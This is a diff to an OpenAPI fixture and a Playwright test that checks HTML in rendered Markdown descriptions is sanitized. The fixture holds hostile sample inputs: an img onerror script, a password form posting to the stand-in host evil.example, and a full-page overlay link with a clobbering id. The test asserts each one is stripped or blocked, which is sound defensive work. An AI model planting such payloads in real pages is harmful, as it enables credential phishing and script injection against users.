@@ -14,6 +14,14 @@ info:
     - two
 
     <img src=x onerror="window.__xss = 1"> See [the site](https://example.com).
+
+    <form action="https://evil.example/"><input name="password" placeholder="Password"><button>Sign in</button></form>
+
+    <a href="https://example.com/" id="clobber" style="position:fixed;inset:0">Overlay</a>
+
+    - [x] shipped
+
+    <details><summary>More</summary>Folded</details>
 servers:
   - url: /v1
 security:
@@ -117,17 +125,25 @@ test('an operation reads as parameters, responses and linked schemas', async ({ 
   await expect(page.getByText('Display name')).toBeVisible();
 });
 
-// Descriptions are Markdown. Whatever HTML an author put in one is cleaned out, and its links
-// open outside the app.
+// Descriptions are Markdown. HTML outside GitHub's allowlist is cleaned out, and links open
+// outside the app.
 test('descriptions render as Markdown, and what they hold cannot run', async ({ page }) => {
   await openShop(page);
   await expect(page.locator('.markdown strong', { hasText: 'the people' })).toBeVisible();
-  await expect(page.locator('.markdown li')).toHaveCount(2);
+  await expect(page.locator('.markdown li')).toHaveCount(3);
   const link = page.getByRole('link', { name: 'the site' });
   await expect(link).toHaveAttribute('target', '_blank');
   await expect(link).toHaveAttribute('rel', 'noopener noreferrer');
   await expect(page.locator('.markdown img')).not.toHaveAttribute('onerror', /.*/);
   expect(await page.evaluate(() => (window as unknown as { __xss?: number }).__xss)).toBeUndefined();
+
+  // No form to type a password into, no styling to lay a link over the page, no id to clobber.
+  await expect(page.locator('.markdown :is(form, button, [style], [id], [name])')).toHaveCount(0);
+  await expect(page.getByRole('link', { name: 'Overlay' })).toBeVisible();
+  // An input survives only as a task list's disabled checkbox.
+  await expect(page.locator('.markdown input:not([type="checkbox"][disabled])')).toHaveCount(0);
+  await expect(page.locator('.markdown input[checked]')).toHaveCount(1);
+  await expect(page.locator('.markdown details summary', { hasText: 'More' })).toBeVisible();
 });
 
 // How to call it is part of reading it: who may, whether a body is required, which response
